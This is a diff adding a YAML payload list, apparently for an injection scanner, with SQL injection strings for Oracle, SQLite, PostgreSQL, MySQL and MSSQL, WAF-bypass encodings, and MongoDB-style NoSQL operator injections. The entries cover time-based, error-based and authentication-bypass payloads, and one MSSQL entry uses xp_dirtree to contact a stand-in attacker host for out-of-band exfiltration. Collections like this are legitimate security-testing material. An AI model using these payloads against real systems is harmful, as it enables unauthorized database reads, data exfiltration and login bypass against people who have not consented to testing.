@@ -1,0 +1,91 @@
+surface: sqli
+version: 1
+entries:
+  - id: sqli-oracle-pipe-sleep
+    payload: "' AND 1=dbms_pipe.receive_message(('a'),3)--"
+    context: query
+    tags: [db-specific, oracle, time-based]
+    risk: read
+    expected: delay
+  - id: sqli-sqlite-randomblob
+    payload: "' AND 1=randomblob(1000000)--"
+    context: query
+    tags: [db-specific, sqlite, time-based]
+    risk: read
+    expected: delay
+  - id: sqli-postgres-generate-series
+    payload: "' AND 1=(SELECT count(*) FROM generate_series(1,3))--"
+    context: query
+    tags: [db-specific, postgresql]
+    risk: read
+  - id: sqli-mysql-gtid
+    payload: "' AND GTID_SUBSET(CONCAT(0x7e,version()),0)--"
+    context: query
+    tags: [db-specific, mysql, error-based]
+    risk: read
+  - id: sqli-mysql-json-keys
+    payload: "' AND JSON_KEYS((SELECT CONVERT((SELECT version()) USING utf8)))--"
+    context: query
+    tags: [db-specific, mysql, error-based]
+    risk: read
+  - id: sqli-mysql-procedure-analyse
+    payload: "' PROCEDURE ANALYSE(EXTRACTVALUE(1,CONCAT(0x7e,version())),1)--"
+    context: query
+    tags: [db-specific, mysql, error-based, aggressive]
+    risk: read
+  - id: sqli-mssql-dirtree-oob
+    payload: "'; EXEC master..xp_dirtree '\\\\attacker.invalid\\share'--"
+    context: query
+    tags: [db-specific, mssql, oob, aggressive]
+    risk: oob
+  - id: sqli-waf-version-comment
+    payload: "'/*!50000OR*/1=1--"
+    context: query
+    tags: [waf-bypass]
+    risk: read
+  - id: sqli-waf-newline
+    payload: "'%0aOR%0a1=1--"
+    context: query
+    tags: [waf-bypass]
+    risk: read
+  - id: sqli-waf-tab
+    payload: "'%09OR%091=1--"
+    context: query
+    tags: [waf-bypass]
+    risk: read
+  - id: sqli-waf-union-newline
+    payload: "' UNION%0aSELECT NULL--"
+    context: query
+    tags: [waf-bypass]
+    risk: read
+  - id: sqli-waf-union-encoded
+    payload: "'%55NION%20SELECT NULL--"
+    context: query
+    tags: [waf-bypass]
+    risk: read
+  - id: nosql-where-sleep
+    payload: '{"$where":"sleep(3000)"}'
+    context: json
+    tags: [nosql, time-based]
+    risk: read
+    expected: delay
+  - id: nosql-regex
+    payload: '{"$regex":".*"}'
+    context: json
+    tags: [nosql]
+    risk: read
+  - id: nosql-expr
+    payload: '{"$expr":{"$eq":[1,1]}}'
+    context: json
+    tags: [nosql]
+    risk: read
+  - id: nosql-function
+    payload: '{"$function":{"body":"return 1"}}'
+    context: json
+    tags: [nosql, aggressive]
+    risk: read
+  - id: nosql-auth-bypass
+    payload: '{"username":{"$ne":""}}'
+    context: json
+    tags: [nosql, auth-bypass]
+    risk: read
